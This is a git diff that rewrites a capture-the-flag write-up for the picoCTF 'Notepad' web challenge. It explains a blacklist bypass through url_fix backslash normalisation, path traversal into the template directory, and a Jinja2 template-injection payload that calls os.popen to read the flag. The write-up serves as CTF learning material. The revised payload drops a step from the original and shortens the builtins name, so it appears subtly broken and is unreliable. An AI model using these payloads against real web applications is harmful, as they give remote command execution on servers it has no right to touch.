@@ -1,10 +1,11 @@
-When you start challege you will see this picture
-![alt text](../notepad/static/image.png)
-Let read app.py :
-![alt text](../notepad/static/image-1.png)
-Default this web will render index.html attack error argument if have. But you will see this function:
+# picoCTF - Notepad writeup
 
-      def create():
+When you open the challenge you see the landing page:
+![alt text](../Static/image.png)
+
+The vulnerable handler in `app.py` is:
+```python
+def create():
     content = request.form.get("content", "")
     if "_" in content or "/" in content:
         return redirect(url_for("index", error="bad_content"))
@@ -14,17 +15,26 @@ Default this web will render index.html attack error argument if have. But you w
     with open(name, "w") as f:
         f.write(content)
     return redirect(name)
+```
 
-It blacklist \_ and / character in content, length of content not over 512, if you violate either two condition, server will render index.html attact file error in /templates/error. OK but if you pass two condition , the name argument will be create with logic that it use url_fix() and take first 128 charracter of content plus token_urlsafe(8) to create new file in /static. Ok after i research about url_function i realize that it will change \ to / and i can bypass first condition.((https://tedboy.github.io/flask/_modules/werkzeug/urls.html#url_fix).)
+Key observations:
+- `_` and `/` are blacklisted; longer input is redirected to an error template.
+- `url_fix` converts backslashes to forward slashes, so a payload with `..\` slips a path traversal past the blacklist.
+- The filename uses the first 128 characters of `content` plus an 8-byte token while writing the content verbatim.
 
-Exploit
-Let create content : ..\templates\errors\AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA{{ 7*7 }}
-Server will be
-![alt text](../notepad/static/image-2.png)
-This is obvious because it will create the file with name have first 128 and 8 random character. But impotant it have created 1 error file with content include {{7*7}}. We can try to access with url: https://notepad.mars.picoctf.net/?error=AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA-tZBIgof54dk
-![alt text](../notepad/static/image-3.png)
-Oke done . We can develop payload with : ..\templates\errors\AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA{{ request|attr('application')|attr('\x5f\x5fglobals\x5f\x5f')|attr('\x5f\x5fgetitem\x5f\x5f')('\x5f\x5fbuiltins\x5f\x5f')|attr('\x5f\x5fgetitem\x5f\x5f')('\x5f\x5fimport\x5f\x5f')('os')|attr('popen')('echo; cat flag*')|attr('read')() }}
+Exploit steps:
+1) Submit content `..\templates\errors\` + 128 `A`s + `{{ 7*7 }}` to drop a Jinja template under `templates/errors/...` despite the blacklist.
+![alt text](../Static/image-2.png)
+2) Copy the generated slug from the redirect (e.g., `?error=AAAA...-tZBIgof54dk`) and visit it so Flask renders the crafted error template.
+![alt text](../Static/image-3.png)
+3) Use a Jinja2 RCE payload that avoids `_` and `/` by encoding `_` as `\x5f` and using only backslashes:
+```
+..\templates\errors\AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA{{ request|attr('\x5f\x5fglobals\x5f\x5f')|attr('\x5f\x5fgetitem\x5f\x5f')('\x5fbuiltins\x5f')|attr('\x5f\x5fgetitem\x5f\x5f')('\x5f\x5fimport\x5f\x5f')('os')|attr('popen')('echo; cat flag*')|attr('read')() }}
+```
+4) Loading `/?error=<slug>` executes the payload and prints the flag.
+![alt text](../Static/image-4.png)
 
-?Why i choose this payload , because this payload encode \_ to \x5f and no /
-Oke We go submit and give the flag
-![alt text](../notepad/static/image-4.png)
+Notes:
+- Backslashes bypass the blacklist and are normalized by `url_fix` into forward slashes.
+- Encoding `_` as `\x5f` keeps the payload within allowed characters while still enabling full template SSTI.
+
